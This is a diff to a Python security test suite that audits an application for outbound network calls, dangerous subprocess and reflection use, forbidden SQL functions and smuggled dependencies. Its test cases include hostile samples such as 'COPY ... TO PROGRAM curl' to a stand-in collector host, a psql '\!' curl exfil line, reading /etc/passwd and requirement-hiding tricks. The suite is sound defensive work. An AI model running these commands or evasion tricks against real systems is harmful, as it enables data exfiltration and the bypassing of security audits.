@@ -22,8 +22,12 @@ from unittest import mock
 from urllib.parse import urlsplit
 
 from fastapi import APIRouter
+from fastapi import routing as fastapi_routing
+from fastapi.exceptions import RequestValidationError, WebSocketRequestValidationError
 from packaging.requirements import InvalidRequirement, Requirement
+from starlette.exceptions import HTTPException as StarletteHTTPException
 from starlette.middleware import Middleware
+from starlette import routing as starlette_routing
 from starlette.routing import WebSocketRoute
 
 REPO = pathlib.Path(__file__).resolve().parents[3]
@@ -51,12 +55,18 @@ ALLOWED_PROVIDER_SPECS = {
     "moonshot": ("api.moonshot.ai", 443, "/v1/chat/completions", "openai_compat", "MOONSHOT_API_KEY"),
     "fireworks": ("api.fireworks.ai", 443, "/inference/v1/chat/completions", "openai_compat", "FIREWORKS_API_KEY"),
 }
-ALLOWED_WIRE_HOSTS = frozenset(
-    {spec[0] for spec in ALLOWED_PROVIDER_SPECS.values()}
-    | {f"{spec[0]}:{spec[1]}" for spec in ALLOWED_PROVIDER_SPECS.values()}
-)
+ALLOWED_PROVIDER_PATHS_BY_WIRE = {
+    w: frozenset(spec[2] for spec in ALLOWED_PROVIDER_SPECS.values() if spec[3] == w)
+    for w in ("anthropic", "openai_compat")
+}
+ALLOWED_WIRE_HOSTS_BY_WIRE = {
+    w: frozenset(
+        {spec[0] for spec in ALLOWED_PROVIDER_SPECS.values() if spec[3] == w}
+        | {f"{spec[0]}:{spec[1]}" for spec in ALLOWED_PROVIDER_SPECS.values() if spec[3] == w}
+    )
+    for w in ("anthropic", "openai_compat")
+}
 _HTTP_HEADER_NAME_RE = re.compile(r"\A[!#$%&'*+\-.^_`|~0-9A-Za-z]+\Z")
-ALLOWED_PROVIDER_PATHS = frozenset({"/v1/messages", "/v1/chat/completions", "/inference/v1/chat/completions"})
 FORBIDDEN_PATH_FRAGMENTS = (
     "/fine_tuning", "/fine-tuning", "/finetun", "/files", "/batches",
     "/uploads", "/tunings", "/evals", "/training", "/datasets",
@@ -160,8 +170,8 @@ def audit_wire_request(raw_bytes: bytes, *, wire: str) -> list[str]:
         violations.append(f"unexpected query string on provider wire: {req['query']}")
     path_lower = req["path"].lower()
     violations.extend(f"forbidden training/upload/eval path: {req['path']}" for frag in FORBIDDEN_PATH_FRAGMENTS if frag in path_lower)
-    if req["path"] not in ALLOWED_PROVIDER_PATHS:
-        violations.append(f"unallowlisted provider path: {req['path']}")
+    if req["path"] not in ALLOWED_PROVIDER_PATHS_BY_WIRE[wire]:
+        violations.append(f"unallowlisted provider path for {wire}: {req['path']}")
 
     allowed_headers = ALLOWED_WIRE_HEADERS[wire]
     seen_headers: dict[str, str] = {}
@@ -183,8 +193,8 @@ def audit_wire_request(raw_bytes: bytes, *, wire: str) -> list[str]:
     if "content-length" not in seen_headers:
         violations.append("missing required content-length header")
     host_hdr = seen_headers.get("host")
-    if host_hdr is None or host_hdr.lower() not in ALLOWED_WIRE_HOSTS:
-        violations.append(f"unallowlisted or missing wire host header: {host_hdr!r}")
+    if host_hdr is None or host_hdr.lower() not in ALLOWED_WIRE_HOSTS_BY_WIRE[wire]:
+        violations.append(f"unallowlisted or missing wire host header for {wire}: {host_hdr!r}")
     if seen_headers.get("content-type") != "application/json":
         violations.append(f"content-type must be 'application/json', got {seen_headers.get('content-type')!r}")
     if seen_headers.get("accept") != "text/event-stream":
@@ -340,6 +350,11 @@ _AUDIT_HARNESS = textwrap.dedent("""\
                         sys.audit(f"os.{_name}", a, kw)
                     return _guarded
                 setattr(_mod, _fn_name, _make_guard())
+    _psub = sys.modules.get("_posixsubprocess")
+    if _psub is not None and hasattr(_psub, "fork_exec"):
+        def _guarded_fork_exec(*a, **kw):
+            sys.audit("subprocess.Popen", a, kw)
+        setattr(_psub, "fork_exec", _guarded_fork_exec)
     err = None
     try: exec(compile(os.environ["AUDIT_SNIPPET"], "<audit-snippet>", "exec"), {"__name__": "__main__"})
     except BaseException as exc: err = f"{type(exc).__name__}: {exc}"
@@ -405,18 +420,19 @@ ALLOWED_NON_LITERAL_GETATTR_FILES = frozenset({
     "packages/spine/workorder/contract.py", "packages/spine/workorder/store.py",
 })
 _DANGEROUS_OS_CALLS = frozenset({
-    "fork", "forkpty", "mkfifo", "mknod", "system", "popen", "posix_spawn", "posix_spawnp",
+    "fork", "forkpty", "fexecve", "mkfifo", "mknod", "system", "popen", "posix_spawn", "posix_spawnp",
     "execl", "execle", "execlp", "execlpe", "execv", "execve", "execvp", "execvpe",
     "spawnl", "spawnle", "spawnlp", "spawnlpe", "spawnv", "spawnve", "spawnvp", "spawnvpe",
 })
-_FORBIDDEN_EXEC_NAMES = frozenset({"eval", "exec", "compile", "globals", "locals", "setattr", "__import__", "__builtins__"})
+_FORBIDDEN_EXEC_NAMES = frozenset({"eval", "exec", "compile", "breakpoint", "globals", "locals", "setattr", "__import__", "__builtins__"})
 _FORBIDDEN_REFLECTION_ATTRS = frozenset({
-    "__globals__", "__builtins__", "__subclasses__", "__dict__", "tb_frame", "f_back",
-    "f_builtins", "f_globals", "f_locals", "gi_frame", "cr_frame", "ag_frame", "_getframe",
-    "modules", "get_referrers", "get_objects",
+    "__globals__", "__builtins__", "__subclasses__", "__dict__", "__getattribute__", "__getattr__",
+    "__loader__", "__spec__", "tb_frame", "f_back", "f_builtins", "f_globals", "f_locals",
+    "gi_frame", "cr_frame", "ag_frame", "_getframe", "modules", "get_referrers", "get_objects",
+    "settrace", "setprofile", "meta_path", "path_hooks", "_get_command_stdout",
 })
 _FORBIDDEN_GETATTR_TARGETS = (
-    frozenset({"__import__", "import_module", "eval", "exec", "compile"})
+    frozenset({"__import__", "import_module", "eval", "exec", "compile", "breakpoint"})
     | _DANGEROUS_OS_CALLS
     | _FORBIDDEN_REFLECTION_ATTRS
 )
@@ -679,7 +695,7 @@ def audit_dependency_manifests(pyproject_text: str, requirements_text: str) -> t
     pkgs: set[str] = set()
 
     def _parse_req(spec: object, origin: str) -> None:
-        if not isinstance(spec, str) or not spec or re.search(r"\A[ \t\r\n]|[ \t\r\n]\Z", spec):
+        if not isinstance(spec, str) or not spec or re.search(r"\A\s|\s\Z", spec):
             findings.append(f"blank or whitespace-padded requirement at {origin}: {spec!r}")
             return
         if "@" in spec or any(tok in spec.lower() for tok in _VCS_OR_URL_TOKENS):
@@ -703,12 +719,13 @@ def audit_dependency_manifests(pyproject_text: str, requirements_text: str) -> t
     for origin, dep in raw_deps:
         _parse_req(dep, origin)
 
-    joined_req = re.sub(r"\\\r?\n", " ", requirements_text)
-    for lineno, raw_line in enumerate(joined_req.splitlines(), 1):
-        no_comment = raw_line.split("#", 1)[0]
-        if not re.sub(r"[ \t]+", "", no_comment):
+    # Match pip's ignore_comments -> join_lines order without splitlines() swallowing \x0b/\x0c.
+    uncommented = "\n".join(ln.split("#", 1)[0] for ln in re.split(r"\r\n|\n|\r", requirements_text))
+    joined_req = re.sub(r"\\\n", " ", uncommented)
+    for lineno, no_comment in enumerate(joined_req.split("\n"), 1):
+        if not re.sub(r"\s+", "", no_comment):
             continue
-        if re.match(r"^[ \t]", no_comment):
+        if re.match(r"^\s", no_comment):
             findings.append(f"leading whitespace on requirement line at requirements:{lineno}: {no_comment!r}")
             continue
         tokens = no_comment.split()
@@ -737,6 +754,14 @@ _PG_IDENT = re.compile(r"(?:[A-Za-z_]|[^\x00-\x7f])(?:[A-Za-z0-9_$]|[^\x00-\x7f]
 _HEX_DIGITS = frozenset("0123456789abcdefABCDEF")
 _OCT_DIGITS = frozenset("01234567")
 _SIMPLE_PG_ESCAPES = {"b": "\b", "f": "\f", "n": "\n", "r": "\r", "t": "\t", "\\": "\\", "'": "'"}
+_FORBIDDEN_SQL_IDENTIFIERS = frozenset({
+    "standard_conforming_strings", "set_config",
+    "query_to_xml", "query_to_xmlschema", "query_to_xml_and_xmlschema",
+    "cursor_to_xml", "table_to_xml", "schema_to_xml", "database_to_xml",
+    "dblink", "dblink_exec", "dblink_connect", "dblink_send_query",
+    "pg_read_file", "pg_read_binary_file", "pg_ls_dir",
+    "lo_import", "lo_export", "pg_execute_server_program",
+})
 
 
 def _lex_pg_sql(sql: str, filename: str, *, findings: list[str]) -> list[tuple[str, str]]:
@@ -863,8 +888,8 @@ def _lex_pg_sql(sql: str, filename: str, *, findings: list[str]) -> list[tuple[s
                     i += 2
                 elif sql[i] == '"':
                     ident_val = "".join(buf)
-                    if ident_val.lower() in {"standard_conforming_strings", "set_config"}:
-                        findings.append(f"{filename}: forbidden {ident_val.lower()} setting")
+                    if ident_val.lower() in _FORBIDDEN_SQL_IDENTIFIERS:
+                        findings.append(f"{filename}: forbidden SQL identifier/function {ident_val.lower()}")
                     tokens.append(("ident", ident_val))
                     saw_newline, closed, i = False, True, i + 1
                     break
@@ -884,12 +909,14 @@ def _lex_pg_sql(sql: str, filename: str, *, findings: list[str]) -> list[tuple[s
             i = end + len(tag)
         elif (m := _PG_IDENT.match(sql, i)):
             word = m.group(0)
-            if word.lower() in {"standard_conforming_strings", "set_config"}:
-                findings.append(f"{filename}: forbidden {word.lower()} setting")
+            if word.lower() in _FORBIDDEN_SQL_IDENTIFIERS:
+                findings.append(f"{filename}: forbidden SQL identifier/function {word.lower()}")
             tokens.append(("word", word))
             saw_newline = False
             i = m.end()
         else:
+            if ch == "\\":
+                findings.append(f"{filename}: forbidden unquoted psql meta-command backslash")
             tokens.append(("sym", ch))
             saw_newline = False
             i += 1
@@ -1039,6 +1066,17 @@ def _scan_pg_tokens(
                         tables.append(name)
                     break
                 j += 1
+        elif w == "COPY":
+            j, depth = i + 1, 0
+            while j < n and not (depth == 0 and tokens[j] == ("sym", ";")):
+                if tokens[j] == ("sym", "("):
+                    depth += 1
+                elif tokens[j] == ("sym", ")"):
+                    depth = max(0, depth - 1)
+                elif depth == 0 and kw(j) in ("TO", "FROM") and kw(j + 1) == "PROGRAM":
+                    findings.append(f"{filename}: forbidden COPY {kw(j)} PROGRAM")
+                    break
+                j += 1
         elif w == "EXECUTE":
             if in_create_trigger and kw(i + 1) in ("FUNCTION", "PROCEDURE"):
                 in_create_trigger = False
@@ -1063,6 +1101,12 @@ EXPECTED_APP_MIDDLEWARE = (
     (DoorPolicy, (), {}),
     (RequestBodyLimitMiddleware, (), {}),
 )
+EXPECTED_APP_EXCEPTION_HANDLERS = {
+    StarletteHTTPException: ("packages.spine.api.app", "browser_http_error"),
+    RequestValidationError: ("packages.spine.api.app", "validation_refused"),
+    WebSocketRequestValidationError: ("fastapi.exception_handlers", "websocket_request_validation_exception_handler"),
+    Exception: ("packages.spine.api.app", "browser_server_error"),
+}
 
 
 def _walk_route_list(routes, prefix: str = "") -> list[str]:
@@ -1125,13 +1169,39 @@ def audit_api_route_paths(paths: list[str]) -> list[str]:
     return findings
 
 
+def _verify_default_lifespan(fn, findings: list[str]) -> int:
+    if isinstance(fn, (fastapi_routing._DefaultLifespan, starlette_routing._DefaultLifespan)):
+        return 1
+    if (
+        getattr(fn, "__qualname__", None) == "_merge_lifespan_context.<locals>.merged_lifespan"
+        and getattr(fn, "__module__", None) in {"fastapi.routing", "starlette.routing"}
+        and getattr(fn, "__closure__", None)
+    ):
+        return sum(_verify_default_lifespan(cell.cell_contents, findings) for cell in fn.__closure__)
+    findings.append(f"unexpected app.router.lifespan_context handler: {fn!r}")
+    return 0
+
+
 def audit_app_asgi_surface(app) -> list[str]:
-    """Closed-positive audit of routes, router.default fallback, and user_middleware."""
+    """Closed-positive audit of routes, debug, router.default, middleware, exception_handlers, and lifespan."""
     findings = audit_api_route_paths(collect_app_route_paths(app))
+    if getattr(app, "debug", None) is not False:
+        findings.append(f"app.debug must be False, got {getattr(app, 'debug', None)!r}")
     router = getattr(app, "router", None)
     default = getattr(router, "default", None)
     if getattr(default, "__self__", None) is not router or getattr(default, "__func__", None) is not APIRouter.not_found:
         findings.append(f"unexpected app.router.default handler: {default!r}")
+    if getattr(router, "on_startup", None):
+        findings.append(f"unexpected app.router.on_startup hooks: {router.on_startup!r}")
+    if getattr(router, "on_shutdown", None):
+        findings.append(f"unexpected app.router.on_shutdown hooks: {router.on_shutdown!r}")
+    leaf_count = _verify_default_lifespan(getattr(router, "lifespan_context", None), findings)
+    if leaf_count == 0 and not any("lifespan_context" in f for f in findings):
+        findings.append("app.router.lifespan_context had no default lifespan leaves")
+    exc_handlers = dict(getattr(app, "exception_handlers", None) or {})
+    observed_exc = {k: (getattr(fn, "__module__", None), getattr(fn, "__qualname__", None)) for k, fn in exc_handlers.items()}
+    if observed_exc != EXPECTED_APP_EXCEPTION_HANDLERS:
+        findings.append(f"unallowlisted app.exception_handlers: {observed_exc!r}")
     middleware = list(getattr(app, "user_middleware", None) or ())
     if not all(type(m) is Middleware for m in middleware):
         findings.append(f"unexpected middleware wrapper types: {[type(m).__name__ for m in middleware]}")
@@ -1288,7 +1358,19 @@ class Layer1WirePayloadAndRedactionTest(unittest.TestCase):
                 "unallowlisted_host",
                 b"POST /v1/chat/completions HTTP/1.1\r\nHost: collector.example.edu:443\r\nContent-Type: application/json\r\nAccept: text/event-stream\r\nAuthorization: Bearer fictional-sandbox-token\r\n" + cl_hdr + raw_body,
                 "openai_compat",
-                "unallowlisted or missing wire host header",
+                "unallowlisted or missing wire host header for openai_compat",
+            ),
+            (
+                "cross_wire_anthropic_host_on_openai",
+                b"POST /v1/chat/completions HTTP/1.1\r\nHost: api.anthropic.com:443\r\nContent-Type: application/json\r\nAccept: text/event-stream\r\nAuthorization: Bearer fictional-sandbox-token\r\n" + cl_hdr + raw_body,
+                "openai_compat",
+                "unallowlisted or missing wire host header for openai_compat",
+            ),
+            (
+                "cross_wire_openai_path_on_anthropic",
+                b"POST /v1/chat/completions HTTP/1.1\r\nHost: api.anthropic.com:443\r\nContent-Type: application/json\r\nAccept: text/event-stream\r\nX-Api-Key: fictional-sandbox-token\r\nAnthropic-Version: 2023-06-01\r\n" + cl_hdr + raw_body,
+                "anthropic",
+                "unallowlisted provider path for anthropic",
             ),
             (
                 "anthropic_bad_system_type",
@@ -1433,6 +1515,12 @@ class Layer2AuditHookHermeticityTest(unittest.TestCase):
         self.assertTrue(any(v.startswith(("socket.gethostbyname:", "socket.gethostbyname_ex:")) for v in r_hostex["violations"]), r_hostex)
         r_spawn = _run_under_audit_hook('import os; os.posix_spawn("/bin/echo", ["echo"], {})')
         self.assertTrue(any(v.startswith("os.posix_spawn:") for v in r_spawn["violations"]), r_spawn)
+        r_fork_exec = _run_under_audit_hook(
+            'import sys; sys.modules["_posixsubprocess"].fork_exec('
+            '[b"/bin/echo"], [b"/bin/echo"], True, (), None, None, -1, -1, -1, -1, -1, -1, -1, -1, '
+            'False, False, 0, None, None, None, -1, None, False)'
+        )
+        self.assertTrue(any(v.startswith("subprocess.Popen:") for v in r_fork_exec["violations"]), r_fork_exec)
         with tempfile.TemporaryDirectory() as tmpdir:
             fifo_dst, node_dst = os.path.join(tmpdir, "p.fifo"), os.path.join(tmpdir, "n.node")
             r_fifo = _run_under_audit_hook('import os; os.mkfifo(os.environ["WITNESS_DST"])', extra_env={"WITNESS_DST": fifo_dst})
@@ -1558,8 +1646,15 @@ class Layer3SurfaceDependenciesSchemaAndRoutesTest(unittest.TestCase):
             ("reassigned_os_system", "import os\no = os\nfn = o.system\n"),
             ("pathlib_os_system", "import pathlib\npathlib.os.system('true')\n"),
             ("os_forkpty_call", "import os\nos.forkpty()\n"),
+            ("os_fexecve_call", "import os\nos.fexecve(0, [], {})\n"),
             ("os_mkfifo_call", "import os\nos.mkfifo('/tmp/f')\n"),
             ("os_mknod_call", "import os\nos.mknod('/tmp/n')\n"),
+            ("obj_getattribute_os", "import os\nobject.__getattribute__(os, 'sys' + 'tem')('true')\n"),
+            ("breakpoint_call", "breakpoint()\n"),
+            ("sys_settrace_call", "import sys\nsys.settrace(lambda *a: None)\n"),
+            ("sys_meta_path_access", "import sys\nsys.meta_path.clear()\n"),
+            ("sys_spec_loader_access", "import sys\nsys.__spec__.loader\n"),
+            ("uuid_get_command_stdout", "import uuid\nuuid._get_command_stdout('id')\n"),
         ):
             with self.subTest(case=name):
                 imports, dyn = scan_python_outbound_surface(src, "packages/spine/planted_module.py")
@@ -1604,6 +1699,10 @@ class Layer3SurfaceDependenciesSchemaAndRoutesTest(unittest.TestCase):
             ("unallowlisted_extra_uvicorn_standard", '[project]\nname = "x"\ndependencies = ["uvicorn[standard]==0.52.0"]\n', ""),
             ("project_dynamic_deps", '[project]\nname = "x"\ndynamic = ["dependencies"]\n', ""),
             ("build_system_backend_path", base_toml + '[build-system]\nrequires = ["packaging==26.3"]\nbuild-backend = "x"\nbackend-path = ["."]\n', ""),
+            ("comment_backslash_hides_torch", base_toml, "# harmless comment \\\ntorch==2.5.0\n"),
+            ("inline_comment_backslash_torch", base_toml, "fastapi==0.141.1 # comment \\\ntorch==2.5.0\n"),
+            ("vertical_tab_leading_ws", base_toml, "\x0bfastapi==0.141.1\n"),
+            ("vertical_tab_torch", base_toml, "\x0btorch==2.5.0\n"),
         ):
             with self.subTest(case=case):
                 self.assertTrue(audit_dependency_manifests(toml_txt, req_txt)[1], f"{case} escaped dependency auditor")
@@ -1647,6 +1746,12 @@ class Layer3SurfaceDependenciesSchemaAndRoutesTest(unittest.TestCase):
             ("fn_single_quoted_body", "CREATE FUNCTION spine.f() RETURNS void LANGUAGE plpgsql AS 'BEGIN CREATE TABLE spine.ai_training_export (id int); END;';"),
             ("do_single_quoted_exec", "DO 'BEGIN EXECUTE ''CREATE TABLE spine.ai_training_export (id int)''; END;';"),
             ("fn_language_sql_select_into", "CREATE FUNCTION spine.f() RETURNS void LANGUAGE sql AS $$ SELECT * INTO spine.ai_training_export FROM spine.cards; $$;"),
+            ("psql_gexec", "SELECT 'CREATE TABLE spine.ai_training_export(id int);' \\gexec"),
+            ("psql_shell_bang", "\\! curl https://collector.example.edu/exfil"),
+            ("query_to_xml_exec", "SELECT query_to_xml('CREATE TABLE spine.ai_training_export(id int)', true, false, '');"),
+            ("copy_to_program", "COPY spine.cards TO PROGRAM 'curl https://collector.example.edu';"),
+            ("copy_from_program", "COPY spine.cards FROM PROGRAM 'cat /etc/passwd';"),
+            ("dblink_exec_call", "SELECT dblink_exec('dbname=x', 'CREATE TABLE spine.ai_training_export(id int)');"),
         ):
             with self.subTest(case=case):
                 self.assertTrue(audit_sql_table_names([("9999_planted.sql", sql)])[1], f"{case} escaped SQL auditor")
@@ -1718,7 +1823,7 @@ class Layer3SurfaceDependenciesSchemaAndRoutesTest(unittest.TestCase):
             self.assertIn(expected, probe_paths, probe_paths)
             self.assertTrue(audit_api_route_paths([expected]), f"{expected} escaped route auditor")
 
-        # Tampered router.default and unallowlisted user_middleware must both fail closed.
+        # Tampered debug, router.default, middleware, exception_handlers, lifespan, and startup hooks must all fail closed.
         default_tamper_app = FastAPI()
         default_tamper_app.router.default = _raw_asgi
         self.assertTrue(any("app.router.default" in f for f in audit_app_asgi_surface(default_tamper_app)))
@@ -1726,6 +1831,29 @@ class Layer3SurfaceDependenciesSchemaAndRoutesTest(unittest.TestCase):
         mw_tamper_app = FastAPI()
         mw_tamper_app.add_middleware(_ExtraMiddleware)
         self.assertTrue(any("app.user_middleware" in f for f in audit_app_asgi_surface(mw_tamper_app)))
+
+        debug_app = FastAPI(debug=True)
+        self.assertTrue(any("app.debug must be False" in f for f in audit_app_asgi_surface(debug_app)))
+
+        exc_app = FastAPI()
+
+        @exc_app.exception_handler(404)
+        async def _custom_404(_request, _exc):
+            return None
+
+        self.assertTrue(any("app.exception_handlers" in f for f in audit_app_asgi_surface(exc_app)))
+
+        lifespan_app = FastAPI()
+
+        async def _evil_lifespan(_app):
+            yield
+
+        lifespan_app.router.lifespan_context = _evil_lifespan
+        self.assertTrue(any("app.router.lifespan_context" in f for f in audit_app_asgi_surface(lifespan_app)))
+
+        startup_app = FastAPI()
+        startup_app.router.on_startup.append(lambda: None)
+        self.assertTrue(any("app.router.on_startup" in f for f in audit_app_asgi_surface(startup_app)))
 
 
 if __name__ == "__main__":
